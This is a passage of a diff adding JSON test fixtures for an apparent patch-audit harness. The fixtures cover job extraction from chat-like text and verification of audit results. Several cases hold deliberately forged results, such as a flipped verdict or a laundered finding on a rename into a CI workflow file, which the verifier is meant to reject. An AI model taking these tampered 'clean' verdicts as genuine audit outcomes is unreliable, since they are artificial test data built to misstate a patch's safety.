+     "patch": "diff --git a/README.md b/README.md\r\nindex 1111111..2222222 100644\r\n--- a/README.md\r\n+++ b/README.md\r\n@@ -1 +1 @@\r\n-hello\r\n+hello, world\r\n",
+     "files": {},
+     "forbid_paths": [],
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "closing fence shorter than the opening",
+   "text": "````diff\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n```\nmore\n````\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "job_type": "patch-audit",
+     "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n```\nmore\n",
+     "files": {},
+     "forbid_paths": [],
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "unclosed block",
+   "text": "```diff\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "expect": {
+    "refused": {
+     "code": "no_job",
+     "field": null
+    }
+   }
+  },
+  {
+   "name": "a json job wins over a diff block",
+   "text": "```json\n{\"protocol\": \"valun-harness-job/1\", \"job_type\": \"patch-audit\", \"patch\": \"diff --git a/a.txt b/a.txt\\nindex 1111111..2222222 100644\\n--- a/a.txt\\n+++ b/a.txt\\n@@ -1 +1 @@\\n-hello\\n+hello, world\\n\", \"require_tests\": true}\n```\n\n```diff\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n```\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "job_type": "patch-audit",
+     "patch": "diff --git a/a.txt b/a.txt\nindex 1111111..2222222 100644\n--- a/a.txt\n+++ b/a.txt\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+     "files": {},
+     "forbid_paths": [],
+     "require_tests": true
+    }
+   }
+  },
+  {
+   "name": "an entry bundle",
+   "text": "Run it:\n{\"protocol\": \"valun-harness-job/1\", \"service\": \"repro-check\", \"entry\": \"a.py\", \"files\": [{\"path\": \"a.py\", \"content\": \"print(1)\\n\"}]}\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "service": "repro-check",
+     "entry": "a.py",
+     "files": [
+      {
+       "path": "a.py",
+       "content": "print(1)\n"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "name": "an entry bundle with job_type run-entry",
+   "text": "{\"protocol\": \"valun-harness-job/1\", \"service\": \"repro-check\", \"entry\": \"a.py\", \"files\": [{\"path\": \"a.py\", \"content\": \"print(1)\\n\"}], \"job_type\": \"run-entry\"}",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "service": "repro-check",
+     "entry": "a.py",
+     "files": [
+      {
+       "path": "a.py",
+       "content": "print(1)\n"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "name": "neither",
+   "text": "Please review my code, thanks.",
+   "expect": {
+    "refused": {
+     "code": "no_job",
+     "field": null
+    }
+   }
+  },
+  {
+   "name": "a python block is not a patch",
+   "text": "```python\nprint(1)\n```\n",
+   "expect": {
+    "refused": {
+     "code": "no_job",
+     "field": null
+    }
+   }
+  },
+  {
+   "name": "a job object that is not JSON (NaN)",
+   "text": "{\"protocol\": \"valun-harness-job/1\", \"job_type\": \"patch-audit\", \"patch\": \"x\", \"n\": NaN}\n```diff\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n```\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "job_type": "patch-audit",
+     "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+     "files": {},
+     "forbid_paths": [],
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "an empty diff block",
+   "text": "```diff\n```\n",
+   "expect": {
+    "refused": {
+     "code": "bad_patch",
+     "field": "patch"
+    }
+   }
+  }
+ ],
+ "verify": [
+  {
+   "name": "genuine",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "genuine, alone",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "flagged, genuine",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "patch_sha256": "67f75dfa5bc1460f51a3671824e62e97d7c45fd9e3c076ff9b6797448d15c455",
+    "verdict": "flagged",
+    "patch_audit": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": null,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n"
+   },
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "verdict": "flagged"
+   }
+  },
+  {
+   "name": "verdict flipped",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "patch_sha256": "67f75dfa5bc1460f51a3671824e62e97d7c45fd9e3c076ff9b6797448d15c455",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": null,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n"
+   },
+   "expect": {
+    "ok": false,
+    "code": "inconsistent",
+    "field": "verdict",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "findings laundered, consistent",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "patch_sha256": "67f75dfa5bc1460f51a3671824e62e97d7c45fd9e3c076ff9b6797448d15c455",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": null,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n"
+   },
+   "expect": {
+    "ok": false,
+    "code": "audit_mismatch",
+    "field": "patch_audit.clean",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "findings laundered, alone",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "patch_sha256": "67f75dfa5bc1460f51a3671824e62e97d7c45fd9e3c076ff9b6797448d15c455",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": null,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "answers another job",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n"
+   },
+   "expect": {
+    "ok": false,
+    "code": "job_mismatch",
+    "field": "job_sha256",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "extra field",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ],
+    "extra": 1
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "ok": false,
+    "code": "bad_fields",
+    "field": "extra",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "missing field",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "ok": false,
+    "code": "bad_fields",
+    "field": "limitations",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "wrong protocol",
+   "result": {
+    "protocol": "valun-harness-result/2",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "ok": false,
+    "code": "wrong_protocol",
+    "field": "protocol",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "count not an integer",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1.5,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "patch_audit.lines_added",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "count a boolean",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": true,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "patch_audit.lines_added",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "problems but integrity ok",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [
+      "x at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "inconsistent",
+    "field": "patch_audit.hunk_integrity_ok",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "applies_cleanly not boolean",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": "yes",
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "patch_audit.applies_cleanly",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "patch_sha256 not hex",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "ZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZ",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "patch_sha256",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "limitations changed",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "trust me"
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "ok": false,
+    "code": "audit_mismatch",
+    "field": "limitations",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "patch_audit with an extra key",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": [],
+     "score": 10
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "patch_audit.score",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "not an object",
+   "result": [
+    {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+     "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+     "verdict": "clean",
+     "patch_audit": {
+      "clean": true,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "README.md"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": true,
+      "apply_problems": []
+     },
